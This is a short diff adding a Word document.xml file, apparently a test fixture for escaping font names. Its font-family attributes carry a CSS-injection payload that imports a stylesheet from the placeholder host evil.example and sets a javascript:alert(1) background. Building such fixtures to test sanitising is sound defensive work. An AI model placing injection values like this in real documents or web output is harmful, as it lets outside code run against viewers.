@@ -1,0 +1,8 @@
+<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">
+<w:body>
+<w:p><w:r><w:rPr><w:rFonts w:ascii="x&quot;; color:red;}@import url(https://evil.example/);body{background:url(javascript:alert(1))}/*" w:hAnsi="x&quot;; color:red;}@import url(https://evil.example/);body{background:url(javascript:alert(1))}/*"/><w:sz w:val="24"/></w:rPr><w:t>EscapedFamily</w:t></w:r></w:p>
+
+<w:sectPr/>
+</w:body>
+</w:document>
